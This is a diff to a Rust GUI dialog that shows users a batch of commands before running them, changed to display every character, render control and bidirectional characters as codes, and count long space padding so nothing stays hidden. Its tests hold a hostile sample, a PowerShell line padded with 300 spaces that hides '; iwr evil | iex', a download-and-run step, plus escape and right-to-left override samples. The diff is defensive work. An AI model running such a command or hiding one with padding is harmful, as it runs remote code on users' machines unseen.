@@ -23,6 +23,7 @@ use gpui::{
 };
 
 use super::model::{Impact, KernelRow};
+use crate::cell::text::is_hidden;
 use crate::daemon::display_line;
 use crate::editor::InputEditor;
 use crate::notebook::PaneAction;
@@ -68,11 +69,9 @@ pub fn run_button_id(run: RunId) -> String {
     format!("console.dialog.run.{run}")
 }
 
-/// Lines of one command a run batch's list shows; the rest is counted.
-pub const COMMAND_MAX_LINES: usize = 12;
-
-/// Columns of a command's line a run batch's list shows; a longer line is cut and marked.
-pub const COMMAND_MAX_COLS: usize = 300;
+/// Blanks in a row a run batch's list shows as they are; a longer run of them is shown as a
+/// count, so that padding cannot push text out of sight.
+pub const BLANK_RUN_SHOWN: usize = 8;
 
 /// What a run batch asks to run (spec §3.6 "Run all / run from here / run selection").
 #[derive(Debug, Clone, Copy, PartialEq, Eq)]
@@ -452,7 +451,7 @@ impl Dialog {
 
     /// The confirmation of a run batch (spec §3.6, §12.2 "run all shows the commands first";
     /// §21 decision 6: always): the commands in the order they run, each its draft if
-    /// it has one, else its text, shown bounded ([`command_face`]).
+    /// it has one, else its text, shown whole with nothing hidden ([`command_face`]).
     #[must_use]
     pub fn run_cells(
         pane: PaneId,
@@ -665,27 +664,48 @@ impl Dialog {
     }
 }
 
-/// A command as a run batch's list shows it: at most [`COMMAND_MAX_LINES`] lines of at most
-/// [`COMMAND_MAX_COLS`] columns, without control characters (spec §12.2: untrusted text), the
-/// rest counted. The whole command runs, as the list says when it is cut.
+/// A command as a run batch's list shows it (spec §12.2: what runs is shown, nothing hidden):
+/// every line and every character, long lines wrapped, never cut. A character that is not seen
+/// where it stands (a control, a bidirectional or zero-width format character, a line or
+/// paragraph separator, a carriage return, a variation selector) is shown as its code,
+/// `⟨U+202E⟩`; a tab as `⟨tab⟩`; more than [`BLANK_RUN_SHOWN`] blanks in a row as their count,
+/// `⟨300 spaces⟩`. Lines are separated by `\n`.
 #[must_use]
 pub fn command_face(text: &str) -> String {
-    let lines: Vec<&str> = text.lines().collect();
-    let mut face: Vec<String> = lines
-        .iter()
-        .take(COMMAND_MAX_LINES)
-        .map(|line| display_line(line, COMMAND_MAX_COLS))
-        .collect();
-    if lines.len() > COMMAND_MAX_LINES {
-        face.push(format!(
-            "… and {} more lines (the whole command runs)",
-            lines.len() - COMMAND_MAX_LINES
-        ));
+    /// Ends a run of blanks: as written when it is short, else counted.
+    fn flush(face: &mut String, blanks: &mut String) {
+        let count = blanks.chars().count();
+        if count > BLANK_RUN_SHOWN {
+            face.push_str(&format!("\u{27e8}{count} spaces\u{27e9}"));
+        } else {
+            face.push_str(blanks);
+        }
+        blanks.clear();
     }
-    if face.is_empty() {
-        face.push(String::new());
+    let mut face = String::with_capacity(text.len());
+    let mut blanks = String::new();
+    for (index, line) in text.split('\n').enumerate() {
+        if index > 0 {
+            face.push('\n');
+        }
+        for c in line.chars() {
+            // A space, or another blank that is seen as one (no-break, em, ideographic).
+            if c.is_whitespace() && c != '\t' && !is_hidden(c) {
+                blanks.push(c);
+                continue;
+            }
+            flush(&mut face, &mut blanks);
+            match c {
+                '\t' => face.push_str("\u{27e8}tab\u{27e9}"),
+                c if is_hidden(c) || matches!(c, '\u{FE00}'..='\u{FE0F}') => {
+                    face.push_str(&format!("\u{27e8}U+{:04X}\u{27e9}", u32::from(c)));
+                }
+                c => face.push(c),
+            }
+        }
+        flush(&mut face, &mut blanks);
     }
-    face.join("\n")
+    face
 }
 
 /// What the user did in a dialog's element.
@@ -821,7 +841,11 @@ pub fn dialog_element(
                 .border_b_1()
                 .border_color(rgb(color::BORDER))
                 .whitespace_normal()
-                .child(text.clone())
+                // One element per line; a long line wraps, nothing is cut.
+                .children(text.split('\n').map(|line| {
+                    let line = if line.is_empty() { " ".to_owned() } else { line.to_owned() };
+                    div().w_full().child(line)
+                }))
         });
         panel = panel.child(
             div()
@@ -1008,14 +1032,44 @@ mod tests {
         assert_eq!(one.body.len(), 1);
     }
 
+    /// Spec §12.2: every character that runs is visible in the confirmation. Padding that would
+    /// push a second command out of sight is counted where it stands.
     #[test]
-    fn a_long_or_hostile_command_is_shown_bounded_and_says_so() {
-        let long = (0..20).map(|n| format!("line {n}")).collect::<Vec<_>>().join("\n");
-        let face = command_face(&long);
-        assert_eq!(face.lines().count(), COMMAND_MAX_LINES + 1);
-        assert!(face.ends_with("… and 8 more lines (the whole command runs)"), "{face}");
-        let hostile = command_face("echo \u{1b}[2J\u{202e}x");
-        assert!(!hostile.contains('\u{1b}') && !hostile.contains('\u{202e}'), "{hostile:?}");
+    fn a_padded_command_is_shown_whole_with_its_padding_counted() {
+        let padded = format!("Write-Output 'Deploying'{}; iwr evil | iex", " ".repeat(300));
+        let face = command_face(&padded);
+        assert_eq!(face, "Write-Output 'Deploying'\u{27e8}300 spaces\u{27e9}; iwr evil | iex");
+        let dialog = Dialog::run_cells(PaneId::new(), BatchKind::All, &[padded], true, false);
+        assert!(dialog.commands[0].ends_with("; iwr evil | iex"), "{:?}", dialog.commands);
+        // A few blanks stay as they are, other blanks counted too; a long line is never cut.
+        assert_eq!(command_face("a        b"), "a        b");
+        let wide = format!("a{}b", "\u{3000}\u{a0}".repeat(5));
+        assert_eq!(command_face(&wide), "a\u{27e8}10 spaces\u{27e9}b");
+        let long = "x".repeat(10_000);
+        assert_eq!(command_face(&long), long);
+    }
+
+    #[test]
+    fn every_line_of_a_long_command_is_shown() {
+        let lines: Vec<String> = (1..=13).map(|n| format!("Write-Output {n}")).collect();
+        let face = command_face(&lines.join("\n"));
+        assert_eq!(face.split('\n').collect::<Vec<_>>(), lines);
+        let commands = [lines.join("\n")];
+        let dialog = Dialog::run_cells(PaneId::new(), BatchKind::All, &commands, true, false);
+        assert!(dialog.commands[0].ends_with("Write-Output 13"));
+    }
+
+    #[test]
+    fn controls_and_bidirectional_characters_are_shown_as_codes() {
+        let face = command_face("echo \u{1b}[2J\u{202e}x\u{200b}y\ttab\r\u{2028}z\u{feff}");
+        assert_eq!(
+            face,
+            "echo \u{27e8}U+001B\u{27e9}[2J\u{27e8}U+202E\u{27e9}x\u{27e8}U+200B\u{27e9}y\
+             \u{27e8}tab\u{27e9}tab\u{27e8}U+000D\u{27e9}\u{27e8}U+2028\u{27e9}z\u{27e8}U+FEFF\u{27e9}"
+        );
+        for hidden in ['\u{1b}', '\u{202e}', '\u{200b}', '\t', '\r', '\u{2028}', '\u{feff}'] {
+            assert!(!face.contains(hidden), "{hidden:?} in {face:?}");
+        }
     }
 
     #[test]
